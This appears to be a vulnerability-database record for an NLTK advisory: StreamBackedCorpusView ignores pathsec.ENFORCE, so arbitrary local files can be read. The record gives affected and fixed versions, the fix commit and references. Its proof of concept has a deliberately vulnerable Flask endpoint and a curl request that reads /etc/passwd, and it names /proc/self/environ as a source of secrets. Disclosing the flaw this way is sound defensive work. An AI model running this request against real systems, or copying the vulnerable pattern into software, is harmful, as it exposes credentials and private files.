@@ -1,0 +1,137 @@
+advisory_id: GHSA-x5ph-mj9p-rfr8
+datasource_id: github_osv/GHSA-x5ph-mj9p-rfr8
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-x5ph-mj9p-rfr8/GHSA-x5ph-mj9p-rfr8.json
+aliases:
+  - CVE-2026-63312
+summary: |
+  NLTK: StreamBackedCorpusView Bypasses pathsec.ENFORCE - Arbitrary Local File Read
+  ## Summary
+  Setting `nltk.pathsec.ENFORCE = True` is documented to sandbox all file access to allowed NLTK data directories and raise `PermissionError` on unauthorized access. However, `StreamBackedCorpusView` opens files via `builtins.open()` directly, bypassing `pathsec.validate_path()` entirely. An attacker who can influence the `fileid` argument can read arbitrary local files regardless of the `ENFORCE` setting.
+
+  ## Details
+  `nltk/pathsec.py:274` defines the enforcement point:
+  ```python
+  def open(file, mode="r", **kwargs):
+      validate_path(file, context="pathsec.open")
+      return builtins.open(file, mode=mode, **kwargs)
+  ```
+
+  `StreamBackedCorpusView._open()` in `nltk/corpus/reader/util.py` bypasses this entirely for string paths:
+
+  ```python
+  # line 171 — no validate_path() call
+  self._eofpos = os.stat(self._fileid).st_size
+
+  # line 208 — calls builtins.open directly
+  self._stream = open(self._fileid, "rb")
+  ```
+
+  Also affected: `XMLCorpusView` and any corpus reader subclass that passes a raw string `fileid` to `StreamBackedCorpusView`.
+
+  ## PoC
+  ```python
+  # poc_server.py — StreamBackedCorpusView pathsec.ENFORCE bypass
+  from flask import Flask, request, jsonify
+  import nltk.pathsec as ps
+  from nltk.corpus.reader.util import StreamBackedCorpusView, read_line_block
+
+  # Strict mode enabled — expected to sandbox all file access
+  ps.ENFORCE = True
+
+  app = Flask(__name__)
+
+  @app.post("/read")
+  def read_file():
+      fname = request.json.get("file")
+      # fileid is user-controlled, passed directly to StreamBackedCorpusView
+      # pathsec.ENFORCE = True is ignored — builtins.open() called internally
+      view = StreamBackedCorpusView(fname, read_line_block, encoding="utf8")
+      return jsonify({"file": fname, "content": view[0]})
+
+  app.run(host="0.0.0.0", port=8000)
+  ```
+  Trigger:
+  ```
+  curl -s -X POST http://localhost:8000/read \
+    -H "Content-Type: application/json" \
+    -d '{"file": "/etc/passwd"}'
+  ```
+  Confirmed on latest stable NLTK. No privileges required.
+
+  ## Impact
+  - **Type:** Arbitrary Local File Read / Security Control Bypass
+  - **CWE:** CWE-22, CWE-284
+  - **OWASP:** A01:2021 – Broken Access Control
+
+  Affects web apps, REST APIs, and multi-tenant NLP pipelines where user input influences the `fileid` passed to NLTK corpus readers. Sensitive targets include `/etc/passwd`, `/proc/self/environ` (may contain `AWS_SECRET_ACCESS_KEY`, `DATABASE_URL`, etc.), and application config files.
+
+  The core issue is that operators who explicitly set `ENFORCE = True` to harden production deployments are left with a **false security guarantee**.
+
+  **Suggested fix:** Replace `builtins.open()` and `os.stat()` in the string-path branch with `nltk.pathsec.open()` and `nltk.pathsec.validate_path()`.
+impacted_packages:
+  - purl: pkg:pypi/nltk
+    affected_versions: vers:pypi/<=3.9.4
+    fixed_versions: vers:pypi/3.10.0
+    affected_packages:
+      - pkg:pypi/nltk@3.9.4
+    fixed_packages:
+      - pkg:pypi/nltk@3.10.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/nltk/nltk
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/nltk/nltk
+        commit: 674ea75accdf08eca3782dee0a9c4ed7e0d0025b
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.7'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-x5ph-mj9p-rfr8/GHSA-x5ph-mj9p-rfr8.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-22
+references:
+  - url: https://github.com/nltk/nltk
+    reference_type:
+    reference_id:
+  - url: https://github.com/nltk/nltk/commit/674ea75accdf08eca3782dee0a9c4ed7e0d0025b
+    reference_type:
+    reference_id:
+  - url: https://github.com/nltk/nltk/pull/3588
+    reference_type:
+    reference_id:
+  - url: https://github.com/nltk/nltk/releases/tag/v3.10.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/nltk/nltk/security/advisories/GHSA-x5ph-mj9p-rfr8
+    reference_type:
+    reference_id:
+  - url: https://github.com/pypa/advisory-database/tree/main/vulns/nltk/PYSEC-2026-3730.yaml
+    reference_type:
+    reference_id:
+  - url: https://www.vulncheck.com/advisories/nltk-streambackedcorpusview-bypasses-pathsec-enforce-arbitrary-file-read
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-63312
+    reference_type:
+    reference_id: CVE-2026-63312
+exploits: []
+status: Published
+date_published: '2026-09-08 15:27:32+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.8'
+  risk_score: '3.9'
